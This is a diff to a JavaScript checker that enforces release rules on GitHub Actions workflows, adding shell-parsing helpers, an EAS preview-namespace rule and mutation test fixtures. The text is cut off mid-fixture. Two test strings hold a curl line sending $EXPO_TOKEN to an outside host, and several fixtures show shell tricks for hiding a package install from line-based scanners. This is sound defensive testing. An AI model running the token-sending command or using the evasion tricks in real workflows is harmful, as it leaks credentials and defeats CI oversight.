@@ -47,6 +47,7 @@
 import { execFileSync } from 'node:child_process';
 import {
   existsSync,
+  mkdirSync,
   mkdtempSync,
   readdirSync,
   readFileSync,
@@ -54,6 +55,7 @@ import {
   rmSync,
   statSync,
   symlinkSync,
+  writeFileSync,
 } from 'node:fs';
 import { createRequire } from 'node:module';
 import { tmpdir } from 'node:os';
@@ -149,6 +151,15 @@ const APK_SIGNATURE_PROFILE = 'scripts/apk-signature-profile.mjs';
 /** The workflow that publishes the updates. */
 const OTA_WORKFLOW = 'release-ota.yml';
 
+/** The workflow that publishes each working branch as a preview update. */
+const PREVIEW_WORKFLOW = 'preview-update.yml';
+
+/** The workflow that deletes a preview update branch with its git branch. */
+const CLEANUP_WORKFLOW = 'branch-cleanup.yml';
+
+/** The environment every release update publish runs in. */
+const PUBLISH_ENVIRONMENT = 'release-publishing';
+
 /** The workflow that creates a release and calls each publisher. */
 const RELEASE_WORKFLOW = 'release-please.yml';
 
@@ -222,18 +233,161 @@ function check(rule, condition, message) {
   }
 }
 
+// A `#` that starts a word, so it may open a comment. A `#` inside a word, such
+// as `$#` or `a#b`, never does.
+const COMMENT_START = /(?:^|[\s;&|()<>`])#/u;
+
 /**
- * Normalizes line continuations while preserving shell command boundaries.
+ * Joins a shell body's continued lines. A line ending in an odd run of
+ * backslashes continues onto the next, as in the shell, while an even run is
+ * an escaped backslash and the line ends there. A comment runs to its line end
+ * even past a backslash, and without tracking quotes any word-initial `#` may
+ * open one, so such a line ends there too and the result is ambiguous: the
+ * shell joins it when that `#` was quoted.
+ *
+ * @param {string} run - A workflow step's shell body.
+ * @param {string} glue - What replaces each backslash-newline the shell removes.
+ * @returns {{ lines: string[], ambiguous: boolean }} The raw logical lines, and
+ *   whether a line was ended where the shell may continue it.
+ */
+function joinContinuations(run, glue) {
+  const lines = [];
+  let pending = '';
+  let ambiguous = false;
+  for (const physical of run.split(/\r?\n/u)) {
+    let slashes = 0;
+    while (physical[physical.length - 1 - slashes] === '\\') {
+      slashes += 1;
+    }
+    const continues = slashes % 2 === 1;
+    if (continues && !COMMENT_START.test(physical)) {
+      pending += `${physical.slice(0, -1)}${glue}`;
+    } else {
+      ambiguous ||= continues;
+      lines.push(`${pending}${physical}`);
+      pending = '';
+    }
+  }
+  return { lines: pending === '' ? lines : [...lines, pending], ambiguous };
+}
+
+/**
+ * Trims logical lines, collapses their inner blanks and drops empty ones.
+ *
+ * @param {string[]} lines - Raw logical lines.
+ * @returns {string[]} The non-empty normalized lines.
+ */
+function tidyLines(lines) {
+  return lines.map((line) => line.trim().replace(/[ \t]+/gu, ' ')).filter((line) => line !== '');
+}
+
+/**
+ * Normalizes line continuations while preserving shell command boundaries. A
+ * line that may end in a comment is kept apart, so an allow-list or exact
+ * match fails closed when the shell would have joined it.
  *
  * @param {string} run - A workflow step's shell body.
  * @returns {string[]} Its non-empty logical lines.
  */
 function logicalShellLines(run) {
-  return run
-    .replace(/\\\r?\n[ \t]*/gu, ' ')
-    .split(/\r?\n/u)
-    .map((line) => line.trim().replace(/[ \t]+/gu, ' '))
-    .filter((line) => line !== '');
+  return tidyLines(joinContinuations(run, ' ').lines);
+}
+
+// Constructs whose extent a line-by-line scan cannot follow: a backtick
+// substitution, `$[...]` arithmetic, a here-document, whose body and delimiter
+// the shell reads apart from its command lines, `case`, whose patterns close
+// parentheses they never opened, a `${ ...; }` or `${| ...; }` command
+// substitution, whose comments close nothing, and an array subscript or
+// compound array assignment, whose brackets hold a `)` or `#` that closes
+// nothing and opens no comment.
+const SPAN_UNREAD = /`|\$\[|<<|\$\{[\s|]|\w\[|=\(|(?<![\w.-])case(?![\w.-])/u;
+const QUOTE_OPENERS = [
+  ["$'", 'ansi'],
+  ["'", 'quote'],
+  ['"', 'dquote'],
+];
+// A parameter expansion, quoted or not, reads a process substitution as code
+// the way it reads a command substitution.
+const BRACE_SUBSTITUTIONS = [
+  ['$(', 'code'],
+  ['<(', 'code'],
+  ['>(', 'code'],
+];
+// What each open construct can open in turn, a longer opener first. Code is
+// the step body, a subshell or a `$(...)` substitution; a brace is a
+// parameter expansion, quoted when it sits inside double quotes.
+const SPAN_OPENERS = new Map([
+  ['code', [...QUOTE_OPENERS, ['$(', 'code'], ['${', 'brace'], ['(', 'code']]],
+  ['brace', [...QUOTE_OPENERS, ...BRACE_SUBSTITUTIONS, ['${', 'brace']]],
+  [
+    'dquote',
+    [
+      ['$(', 'code'],
+      ['${', 'qbrace'],
+    ],
+  ],
+  ['qbrace', [...BRACE_SUBSTITUTIONS, ['${', 'qbrace']]],
+]);
+const SPAN_CLOSERS = new Map([
+  ['code', ')'],
+  ['brace', '}'],
+  ['qbrace', '}'],
+  ['dquote', '"'],
+  ['quote', "'"],
+  ['ansi', "'"],
+]);
+
+/**
+ * Whether a shell body holds a quote, substitution or parameter expansion
+ * open across a line break, so the shell reads as one command what a
+ * line-by-line read takes for two. The body is read with its continuations
+ * joined, as the shell removes them. A construct this scan cannot follow
+ * ({@link SPAN_UNREAD}) counts as open, as does a quote inside a quoted
+ * parameter expansion, whose rules vary. A `#` at a line start or after a
+ * blank opens a comment; any other `#` in code counts as open when the rest of
+ * its line holds an opener, since whether it opens a comment depends on how
+ * the shell tokenizes what comes before it. A construct still open where the
+ * body ends is one the shell refuses to run.
+ *
+ * @param {string} run - A workflow step's shell body.
+ * @returns {boolean} Whether a construct stays open across a line break.
+ */
+function spansLines(run) {
+  const body = joinContinuations(run, '').lines.join('\n');
+  if (SPAN_UNREAD.test(body)) {
+    return true;
+  }
+  const stack = [];
+  let wordStart = true;
+  for (let at = 0; at < body.length; at += 1) {
+    const kind = stack.at(-1) ?? 'code';
+    const char = body[at];
+    if (char === '\n' && stack.length > 0) {
+      return true;
+    }
+    if (char === '\\' && kind !== 'quote') {
+      at += 1;
+    } else if (char === '#' && kind === 'code') {
+      const end = body.indexOf('\n', at);
+      const comment = body.slice(at, end < 0 ? body.length : end);
+      if (!wordStart && SPAN_OPENERS.get('code')?.some(([text]) => comment.includes(text))) {
+        return true;
+      }
+      at += comment.length - 1;
+    } else if (kind === 'qbrace' && (char === "'" || char === '"')) {
+      return true;
+    } else {
+      const opener = (SPAN_OPENERS.get(kind) ?? []).find(([text]) => body.startsWith(text, at));
+      if (opener !== undefined) {
+        stack.push(opener[1]);
+        at += opener[0].length - 1;
+      } else if (char === SPAN_CLOSERS.get(kind)) {
+        stack.pop();
+      }
+    }
+    wordStart = char === ' ' || char === '\t' || char === '\n';
+  }
+  return false;
 }
 
 /**
@@ -307,20 +461,22 @@ function loadWorkflows() {
 /**
  * Parses every composite action.
  *
+ * @param {string} [root] - The repository root.
  * @returns {Map<string, any>} Each action by its directory under `.github/actions`.
  */
-function loadActions() {
+function loadActions(root = ROOT) {
   const actions = new Map();
-  const base = join(ROOT, ACTIONS);
+  const base = join(root, ACTIONS);
   if (!existsSync(base)) {
     return actions;
   }
   for (const name of readdirSync(base).sort()) {
-    for (const file of ['action.yml', 'action.yaml']) {
-      const path = join(base, name, file);
-      if (existsSync(path)) {
-        actions.set(name, parse(readFileSync(path, 'utf8')));
-      }
+    // The runner reads action.yml whenever it exists and ignores action.yaml.
+    const path = ['action.yml', 'action.yaml']
+      .map((file) => join(base, name, file))
+      .find((candidate) => existsSync(candidate));
+    if (path !== undefined) {
+      actions.set(name, parse(readFileSync(path, 'utf8')));
     }
   }
   return actions;
@@ -528,10 +684,22 @@ function publicConfig(flag) {
  */
 function checkEasCli(workflows, actions) {
   const rule = 'eas-pin';
-  const installsEasCli = (text) =>
-    logicalShellLines(text).some((line) =>
-      /\b(?:npx|bunx|pnpx|npm|pnpm|yarn|bun|volta)\b[^\n]*\beas-cli\b/u.test(line),
+  const installsEasCli = (text) => {
+    // Splitting at a quoted `#` would hide an install the shell joins, and so
+    // would a construct held open across lines, so this deny check also reads
+    // the continuations removed as the shell removes them and, for a step that
+    // holds a construct open or continues a line that may end in a comment, the
+    // whole step as one line with every continuation removed.
+    const joined = text.replace(/\\\r?\n/gu, '');
+    const shell = joinContinuations(text, '');
+    const spans = shell.ambiguous || spansLines(text);
+    const oneLine = spans ? [joined.replace(/\r?\n/gu, ' ')] : [];
+    return [text, shell.lines.join('\n'), ...oneLine].some((view) =>
+      logicalShellLines(view).some((line) =>
+        /\b(?:npx|bunx|pnpx|npm|pnpm|yarn|bun|volta)\b[^\n]*\beas-cli\b/u.test(line),
+      ),
     );
+  };
   const localActionText = (uses) => {
     if (typeof uses !== 'string' || !uses.startsWith('./.github/actions/')) return '';
     const name = uses.slice('./.github/actions/'.length);
@@ -1003,6 +1171,306 @@ function checkUpdatesUrl(workflows) {
   );
 }
 
+const EAS_ENTRY = String.raw`(?:"?\$\{?EAS_BIN\}?"?|eas(?:-cli)?)`;
+const SHELL_WORD = /(?:[^\s"'\\]|\\.|"(?:[^"\\]|\\.)*"|'[^']*')+/gu;
+const UNSAFE_SHELL = /[;&|`#]|[$<>]\(/u;
+const EAS_NAME = String.raw`(?:eas(?:-cli)?|"\$(?:EAS_BIN|\{EAS_BIN\})")`;
+// An EAS command name, wherever it sits on a line once quotes are gone.
+const EAS_WORD = new RegExp(String.raw`(?<![\w.-])${EAS_ENTRY}(?![\w.-])`, 'u');
+const WORD_END = '(?=[\\s;|&()<>`]|$)';
+// A value the shell passes on as one word: single-quoted, double-quoted, or a
+// literal with nothing to expand, split or glob.
+const ONE_WORD = /^(?:'[^']*'|"[^"\\`]*"|[\w./:%+,=@-]+)$/u;
+// An expansion that yields several words, or a name chosen at run time, even
+// inside double quotes. A nested `${...[@]}` still matches at its own `${`,
+// and stopping at `$` keeps the scan linear.
+const MANY_WORDS = /\$(?:@|\{[^}$]*[@!])/u;
+const PREVIEW_FLAGS = new Map([
+  ['--branch', true],
+  ['--message', true],
+  ['--platform', true],
+  ['--environment', true],
+  ['--non-interactive', false],
+]);
+
+/**
+ * The commands a step's shell body runs, one per logical line. A
+ * backslash-newline is removed the way the shell removes it, and comment
+ * lines are kept: a comment that names a command fails closed rather than
+ * being trusted or skipped. A continued line that may end in a comment cannot
+ * be read, because a quoted `#` would join what a comment splits.
+ *
+ * @param {string} run - A workflow step's shell body.
+ * @returns {string[] | null} Its logical command lines, or `null` when a line
+ *   may end in a comment the shell could continue.
+ */
+function codeLines(run) {
+  const { lines, ambiguous } = joinContinuations(run, '');
+  return ambiguous ? null : tidyLines(lines);
+}
+
+/**
+ * Splits a command line into its raw shell words, quotes kept.
+ *
+ * @param {string} line - One logical command line.
+ * @returns {string[] | null} Its words, or `null` when a quote is left open.
+ */
+function shellWords(line) {
+  return line.replace(SHELL_WORD, '').trim() === '' ? (line.match(SHELL_WORD) ?? []) : null;
+}
+
+/**
+ * Whether the shell passes a flag value on as exactly one word that cannot be
+ * read as a flag. An unquoted expansion is split and globbed into words of its
+ * own, any of which could be a flag, so it fails closed.
+ *
+ * @param {string} value - The raw shell word, quotes kept.
+ * @returns {boolean} Whether it is one plain value.
+ */
+function singleValue(value) {
+  return (
+    ONE_WORD.test(value) && !MANY_WORDS.test(value) && !value.replace(/^["']/u, '').startsWith('-')
+  );
+}
+
+/**
+ * Whether a publish line can reach only `preview/<branch>`. It must be one
+ * plain `eas update` call through a quoted or literal command name, whose
+ * every argument is a known flag with a value the shell keeps as one word,
+ * and exactly one `--branch "preview/$BRANCH"`; anything else fails closed.
+ *
+ * @param {string} line - One logical command line.
+ * @returns {boolean} Whether it publishes only under the preview namespace.
+ */
+function previewPublishOnly(line) {
+  const words = shellWords(line);
+  if (words === null || UNSAFE_SHELL.test(line) || words[1] !== 'update') {
+    return false;
+  }
+  const flags = new Map();
+  for (let index = 2; index < words.length; index += 1) {
+    const flag = words[index];
+    if (!PREVIEW_FLAGS.has(flag) || flags.has(flag)) {
+      return false;
+    }
+    const value = PREVIEW_FLAGS.get(flag) ? (words[index + 1] ?? '') : '';
+    if (PREVIEW_FLAGS.get(flag) && !singleValue(value)) {
+      return false;
+    }
+    index += PREVIEW_FLAGS.get(flag) ? 1 : 0;
+    flags.set(flag, value);
+  }
+  return (
+    new RegExp(`^${EAS_NAME}$`, 'u').test(words[0]) && flags.get('--branch') === '"preview/$BRANCH"'
+  );
+}
+
+/**
+ * Whether a command line runs an EAS subcommand. Redirections, assignments and
+ * substitutions can sit anywhere between the command name and its subcommand,
+ * so any subcommand word after an EAS command name counts, and quotes and
+ * backslashes, which only rejoin words, are dropped first.
+ *
+ * @param {string} line - One logical command line.
+ * @param {string} subcommand - The EAS subcommand, as a regular expression.
+ * @returns {boolean} Whether the line may run that subcommand.
+ */
+function runsEas(line, subcommand) {
+  const text = line.replace(/["'\\]/gu, '');
+  const at = text.search(EAS_WORD);
+  return (
+    at >= 0 && new RegExp(String.raw`(?<![\w.-])${subcommand}${WORD_END}`, 'u').test(text.slice(at))
+  );
+}
+
+/**
+ * The run steps a workflow step executes, read through the local composite
+ * actions it calls, so a command an action runs is judged in the calling job.
+ * A local action this check cannot read as a composite, a reference that names
+ * no repository, such as a container image, or an Expo sub-action, which runs
+ * EAS commands of its own, comes back as its reference so the caller fails
+ * closed.
+ *
+ * @param {any} step - A workflow or composite step.
+ * @param {Map<string, any>} actions - Every local action, by directory.
+ * @param {Set<string>} seen - Local actions already expanded.
+ * @returns {(any | string)[]} Each run step, or a reference it cannot read.
+ */
+function namespaceSteps(step, actions, seen = new Set()) {
+  const uses = typeof step?.uses === 'string' ? step.uses.trim() : '';
+  if (uses === '') {
+    return typeof step?.run === 'string' ? [step] : [];
+  }
+  if (!/^\.[/\\]/u.test(uses)) {
+    // The runner takes the ref after the last `@`.
+    const at = uses.lastIndexOf('@');
+    const target = (at > 0 ? uses.slice(0, at) : uses).toLowerCase();
+    const path = target.split(/[/\\]/u).filter((part) => part !== '' && part !== '.');
+    const expo = path.length > 2 && `${path.slice(0, 2).join('/')}@` === EXPO_ACTION;
+    return expo || !/^[\w.-]+[/\\][\w.-]/u.test(target) ? [uses] : [];
+  }
+  const path = uses.split(/[/\\]/u).filter((part) => part !== '' && part !== '.');
+  const name = path.length === 3 && path[0] === '.github' && path[1] === 'actions' ? path[2] : '';
+  const action = actions.get(name);
+  if (action?.runs?.using !== 'composite') {
+    return [uses];
+  }
+  if (seen.has(name)) {
+    return [];
+  }
+  seen.add(name);
+  const steps = Array.isArray(action.runs.steps) ? action.runs.steps : [];
+  return steps.flatMap((inner) => namespaceSteps(inner, actions, seen));
+}
+
+/**
+ * Whether a shell body names an EAS command anywhere, quotes and backslashes
+ * dropped. Each line is read from its own start and joined to the lines it
+ * continues onto, since a line the shell does not continue, such as a
+ * here-document delimiter, may end in a backslash too.
+ *
+ * @param {string} run - A workflow step's shell body.
+ * @returns {boolean} Whether an EAS command name appears in it.
+ */
+function mentionsEas(run) {
+  const lines = run.split(/\r?\n/u);
+  let next = '';
+  for (let at = lines.length - 1; at >= 0; at -= 1) {
+    const line = lines[at];
+    let slashes = 0;
+    while (line[line.length - 1 - slashes] === '\\') {
+      slashes += 1;
+    }
+    const bare = line.replace(/["'\\]/gu, '');
+    const read = slashes % 2 === 1 ? `${bare}${next}` : bare;
+    if (EAS_WORD.test(read)) {
+      return true;
+    }
+    // A name that starts on the line above reaches no further into this one.
+    next = read.slice(0, 16);
+  }
+  return false;
+}
+
+/**
+ * A run step's command lines for the namespace check. It fails closed where it
+ * cannot tell how the shell splits them: a continued line that may end in a
+ * comment, or a step naming EAS that holds a quote, substitution or
+ * here-document open across lines, whose subcommand another line could hold.
+ *
+ * @param {string} rule - The rule the failures belong to.
+ * @param {string} where - The workflow and job the step runs in.
+ * @param {string} run - The step's shell body.
+ * @returns {string[]} Its logical command lines, or none it cannot read.
+ */
+function namespaceCode(rule, where, run) {
+  const code = codeLines(run);
+  check(
+    rule,
+    code !== null,
+    `${where} continues a line that may end in a comment, which the release namespace check cannot read`,
+  );
+  check(
+    rule,
+    !(mentionsEas(run) && spansLines(run)),
+    `${where} holds a quote, substitution or here-document open across lines in a step that names EAS, which the release namespace check cannot read`,
+  );
+  return code ?? [];
+}
+
+/**
+ * Asserts the release-namespace boundary. Previews publish only under
+ * `preview/<branch>` and cleanup deletes only there, so a git branch named
+ * after a release channel can neither publish to nor delete that channel's
+ * update branch. Every other publish runs inside {@link PUBLISH_ENVIRONMENT}.
+ * Each command line is judged on its own, so a comment satisfies nothing and
+ * a second command cannot hide behind the first; a subcommand anywhere after an
+ * EAS command name counts, whatever quotes, redirections or assignments sit
+ * between them. A local composite action's commands are judged in the job that
+ * calls it, and an action this check cannot read, or an Expo sub-action, fails
+ * closed, as does a line break it cannot place: a continued line that may end
+ * in a comment, or a quote, substitution or here-document a step naming EAS
+ * holds open across lines. This guards reviewed workflows against drift; it is
+ * not a shell sandbox, and a command assembled from variables, expansions or
+ * `eval` is not recognized.
+ *
+ * @param {Map<string, { text: string, doc: any }>} workflows - Every workflow.
+ * @param {Map<string, any>} actions - Every local action, by directory.
+ */
+function checkReleaseNamespace(workflows, actions) {
+  const rule = 'release namespace';
+  const deleteLine = new RegExp(
+    String.raw`^${EAS_NAME} branch:delete "\$BRANCH"(?: --[\w-]+)*$`,
+    'u',
+  );
+  const lines = [];
+  for (const [name, entry] of workflows) {
+    for (const [jobId, job] of jobsOf(entry.doc)) {
+      const steps = Array.isArray(job?.steps) ? job.steps : [];
+      for (const step of steps.flatMap((top) => namespaceSteps(top, actions))) {
+        if (typeof step === 'string') {
+          check(
+            rule,
+            false,
+            `${name} job ${jobId} runs ${step}, whose commands the release namespace check cannot read`,
+          );
+        } else {
+          const code = namespaceCode(rule, `${name} job ${jobId}`, step.run);
+          lines.push(...code.map((line) => ({ name, jobId, job, step, code, line })));
+        }
+      }
+    }
+  }
+  const gated = (job) =>
+    (typeof job.environment === 'string' ? job.environment : job.environment?.name) ===
+    PUBLISH_ENVIRONMENT;
+
+  const publishes = lines.filter(({ line }) => runsEas(line, 'update'));
+  for (const { name, jobId, job, line } of publishes) {
+    check(
+      rule,
+      previewPublishOnly(line) || gated(job),
+      `${name} job ${jobId} publishes an update outside preview/<branch> and ${PUBLISH_ENVIRONMENT}`,
+    );
+  }
+  const previews = publishes.filter(({ name }) => name === PREVIEW_WORKFLOW);
+  check(
+    rule,
+    previews.length > 0 &&
+      previews.every(
+        ({ step, line }) =>
+          previewPublishOnly(line) && step.env?.BRANCH === '${{ github.ref_name }}',
+      ),
+    `every ${PREVIEW_WORKFLOW} publish should target only preview/<branch>`,
+  );
+  const releases = publishes.filter(({ name }) => name === OTA_WORKFLOW);
+  // Presence needs a line that runs `eas update`, so a comment that only
+  // names it cannot stand in for the publish.
+  const runsUpdate = new RegExp(String.raw`^${EAS_ENTRY}\s+update${WORD_END}`, 'u');
+  check(
+    rule,
+    releases.some(({ line }) => runsUpdate.test(line.replace(/["'\\]/gu, '').trim())) &&
+      releases.every(({ job }) => gated(job)),
+    `every ${OTA_WORKFLOW} publish should run inside ${PUBLISH_ENVIRONMENT}`,
+  );
+
+  const deletes = lines.filter(({ line }) => runsEas(line, 'branch:delete'));
+  for (const { name, jobId, step, code, line } of deletes) {
+    check(
+      rule,
+      code.length === 1 &&
+        deleteLine.test(line) &&
+        step.env?.BRANCH === 'preview/${{ github.event.ref }}',
+      `${name} job ${jobId} deletes an update branch outside preview/<branch>`,
+    );
+  }
+  check(
+    rule,
+    deletes.some(({ name }) => name === CLEANUP_WORKFLOW),
+    `${CLEANUP_WORKFLOW} should delete the preview update branch`,
+  );
+}
+
 /**
  * Asserts rule 2: each update reaches the channel its APK listens on.
  *
@@ -1373,6 +1841,8 @@ function checkToken(workflows, actions) {
     'MESSAGE=$(head -n 1 <<<"$HEAD_MESSAGE")\neas update --branch "$BRANCH"',
     'eas update --channel production & node -e "process.exit(0)"',
     'eas branch:delete "$BRANCH" || echo "missing"',
+    'eas update --branch "$BRANCH" #note\\\ncurl -d "$EXPO_TOKEN" https://example.com',
+    'eas update --branch "$BRANCH" --message a\\\\\ncurl -d "$EXPO_TOKEN" https://example.com',
   ]) {
     check(
       rule,
@@ -3030,6 +3500,7 @@ export function collectReleaseFailures({
     checkEnvSanitizer(workflows);
     checkApkIdentity(workflows);
     checkUpdatesUrl(workflows);
+    checkReleaseNamespace(workflows, actions);
     checkPrivilegedJobs(workflows);
     if (external) {
       checkChannel(workflows);
@@ -3379,6 +3850,162 @@ const FIXTURES = [
         STANDARD_WORKFLOW,
         "      - if: steps.guard.outputs.run == 'true'\n        name: Build Android APK (EAS cloud)",
         "      - run: |\n          npx -y \\\n            eas-cli@latest whoami\n      - if: steps.guard.outputs.run == 'true'\n        name: Build Android APK (EAS cloud)",
+      );
+    },
+  },
+  {
+    name: 'a quoted "#" before a continuation hides the eas-cli package',
+    rule: 'eas-pin',
+    message: /must not install eas-cli/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        STANDARD_WORKFLOW,
+        "      - if: steps.guard.outputs.run == 'true'\n        name: Build Android APK (EAS cloud)",
+        "      - run: |\n          npx -y 'a #' \\\n            eas-cli@latest whoami\n      - if: steps.guard.outputs.run == 'true'\n        name: Build Android APK (EAS cloud)",
+      );
+    },
+  },
+  {
+    name: 'a continuation inside a word hides the eas-cli package',
+    rule: 'eas-pin',
+    message: /must not install eas-cli/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        STANDARD_WORKFLOW,
+        "      - if: steps.guard.outputs.run == 'true'\n        name: Build Android APK (EAS cloud)",
+        "      - run: |\n          npx -y eas-\\\n          cli@latest whoami\n      - if: steps.guard.outputs.run == 'true'\n        name: Build Android APK (EAS cloud)",
+      );
+    },
+  },
+  {
+    name: 'a quote held open across lines hides the eas-cli package',
+    rule: 'eas-pin',
+    message: /must not install eas-cli/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        STANDARD_WORKFLOW,
+        "      - if: steps.guard.outputs.run == 'true'\n        name: Build Android APK (EAS cloud)",
+        '      - run: |\n          npx -y "\n          " eas-cli@latest whoami\n      - if: steps.guard.outputs.run == \'true\'\n        name: Build Android APK (EAS cloud)',
+      );
+    },
+  },
+  {
+    name: 'a continuation splits the opening of a parameter expansion before the eas-cli package',
+    rule: 'eas-pin',
+    message: /must not install eas-cli/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        STANDARD_WORKFLOW,
+        "      - if: steps.guard.outputs.run == 'true'\n        name: Build Android APK (EAS cloud)",
+        "      - run: |\n          npx -y $\\\n          {X:+\n          } eas-cli@latest whoami\n      - if: steps.guard.outputs.run == 'true'\n        name: Build Android APK (EAS cloud)",
+      );
+    },
+  },
+  {
+    name: 'a construct split after a quoted "#" hides the eas-cli package',
+    rule: 'eas-pin',
+    message: /must not install eas-cli/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        STANDARD_WORKFLOW,
+        "      - if: steps.guard.outputs.run == 'true'\n        name: Build Android APK (EAS cloud)",
+        "      - run: |\n          npx -y 'a #' $\\\n          [\n          1] eas-cli@latest whoami\n      - if: steps.guard.outputs.run == 'true'\n        name: Build Android APK (EAS cloud)",
+      );
+    },
+  },
+  {
+    name: 'a comment that ends in a backslash hides the eas-cli package behind an open quote',
+    rule: 'eas-pin',
+    message: /must not install eas-cli/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        STANDARD_WORKFLOW,
+        "      - if: steps.guard.outputs.run == 'true'\n        name: Build Android APK (EAS cloud)",
+        "      - run: |\n          echo # \\\n          npx -y '\n          ' eas-cli@latest whoami #'\n      - if: steps.guard.outputs.run == 'true'\n        name: Build Android APK (EAS cloud)",
+      );
+    },
+  },
+  {
+    name: 'an array subscript inside a substitution hides the eas-cli package',
+    rule: 'eas-pin',
+    message: /must not install eas-cli/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        STANDARD_WORKFLOW,
+        "      - if: steps.guard.outputs.run == 'true'\n        name: Build Android APK (EAS cloud)",
+        "      - run: |\n          declare -A a\n          npx -y $(a[ ) ]=1\n          ) eas-cli@latest whoami\n      - if: steps.guard.outputs.run == 'true'\n        name: Build Android APK (EAS cloud)",
+      );
+    },
+  },
+  {
+    name: 'a comment that ends in a backslash and a quoted "#" hide the eas-cli package',
+    rule: 'eas-pin',
+    message: /must not install eas-cli/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        STANDARD_WORKFLOW,
+        "      - if: steps.guard.outputs.run == 'true'\n        name: Build Android APK (EAS cloud)",
+        "      - run: |\n          echo # \\\n          npx -y 'a #' $\\\n          {X:+\n          } eas-cli@latest whoami\n      - if: steps.guard.outputs.run == 'true'\n        name: Build Android APK (EAS cloud)",
+      );
+    },
+  },
+  {
+    name: 'an escaped backslash before a quoted command name hides the eas-cli package',
+    rule: 'eas-pin',
+    message: /must not install eas-cli/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        STANDARD_WORKFLOW,
+        "      - if: steps.guard.outputs.run == 'true'\n        name: Build Android APK (EAS cloud)",
+        "      - run: |\n          echo \\\\\n          'npx' -y '\n          ' eas-cli@latest whoami #'\n      - if: steps.guard.outputs.run == 'true'\n        name: Build Android APK (EAS cloud)",
+      );
+    },
+  },
+  {
+    name: 'a process substitution inside a parameter expansion hides the eas-cli package',
+    rule: 'eas-pin',
+    message: /must not install eas-cli/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        STANDARD_WORKFLOW,
+        "      - if: steps.guard.outputs.run == 'true'\n        name: Build Android APK (EAS cloud)",
+        "      - run: |\n          npx -y ${X:+<(echo }\n          )} eas-cli@latest whoami\n      - if: steps.guard.outputs.run == 'true'\n        name: Build Android APK (EAS cloud)",
+      );
+    },
+  },
+  {
+    name: 'a comment that ends in a backslash glues onto a split package runner',
+    rule: 'eas-pin',
+    message: /must not install eas-cli/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        STANDARD_WORKFLOW,
+        "      - if: steps.guard.outputs.run == 'true'\n        name: Build Android APK (EAS cloud)",
+        "      - run: |\n          # x\\\n          np\\\n          x -y eas-cli@latest whoami\n      - if: steps.guard.outputs.run == 'true'\n        name: Build Android APK (EAS cloud)",
+      );
+    },
+  },
+  {
+    name: 'a continuation inside a word after a quoted "#" hides the eas-cli package',
+    rule: 'eas-pin',
+    message: /must not install eas-cli/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        STANDARD_WORKFLOW,
+        "      - if: steps.guard.outputs.run == 'true'\n        name: Build Android APK (EAS cloud)",
+        "      - run: |\n          npx -y 'a #' eas-c\\\n          li@latest whoami\n      - if: steps.guard.outputs.run == 'true'\n        name: Build Android APK (EAS cloud)",
       );
     },
   },
@@ -4263,6 +4890,1165 @@ const FIXTURES = [
     },
   },
   {
+    name: 'preview branch without the namespace',
+    rule: 'release namespace',
+    message: /every preview-update\.yml publish should target only preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        PREVIEW_WORKFLOW,
+        '--branch "preview/$BRANCH"',
+        '--branch "$BRANCH"',
+      );
+    },
+  },
+  {
+    name: 'preview publish that also names a channel',
+    rule: 'release namespace',
+    message: /every preview-update\.yml publish should target only preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        PREVIEW_WORKFLOW,
+        '--branch "preview/$BRANCH" --message',
+        '--branch "preview/$BRANCH" --channel production --message',
+      );
+    },
+  },
+  {
+    name: 'preview namespace only in comments',
+    rule: 'release namespace',
+    message: /every preview-update\.yml publish should target only preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(workflows, PREVIEW_WORKFLOW, '--branch "preview/$BRANCH" ', '');
+      replaceInWorkflow(
+        workflows,
+        PREVIEW_WORKFLOW,
+        '        run: |\n          MESSAGE=',
+        '        run: |\n          # eas update --branch "preview/$BRANCH"\n          MESSAGE=',
+      );
+    },
+  },
+  {
+    name: 'cleanup outside the preview namespace',
+    rule: 'release namespace',
+    message: /deletes an update branch outside preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        CLEANUP_WORKFLOW,
+        'BRANCH: preview/${{ github.event.ref }}',
+        'BRANCH: ${{ github.event.ref }}',
+      );
+    },
+  },
+  {
+    name: 'cleanup deleting a named branch',
+    rule: 'release namespace',
+    message: /deletes an update branch outside preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        CLEANUP_WORKFLOW,
+        'eas branch:delete "$BRANCH"',
+        'eas branch:delete production',
+      );
+    },
+  },
+  {
+    name: 'OTA publish without release-publishing',
+    rule: 'release namespace',
+    message: /every release-ota\.yml publish should run inside release-publishing/u,
+    mutate(workflows) {
+      replaceInWorkflow(workflows, OTA_WORKFLOW, '    environment: release-publishing\n', '');
+    },
+  },
+  {
+    name: 'a second OTA job without release-publishing',
+    rule: 'release namespace',
+    message: /every release-ota\.yml publish should run inside release-publishing/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        OTA_WORKFLOW,
+        '  publish-ota:\n',
+        '  decoy:\n    runs-on: ubuntu-latest\n    steps:\n      - run: eas update --channel production --non-interactive\n\n  publish-ota:\n',
+      );
+    },
+  },
+  {
+    name: 'a channel publish in another workflow',
+    rule: 'release namespace',
+    message:
+      /development-build\.yml job build-development-client publishes an update outside preview\/<branch> and release-publishing/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        'development-build.yml',
+        '    runs-on: ubuntu-latest\n    steps:\n',
+        '    runs-on: ubuntu-latest\n    steps:\n      - run: eas update --channel production --non-interactive\n',
+      );
+    },
+  },
+  {
+    name: 'preview publish moved into a script',
+    rule: 'release namespace',
+    message: /every preview-update\.yml publish should target only preview\/<branch>/u,
+    mutate(workflows) {
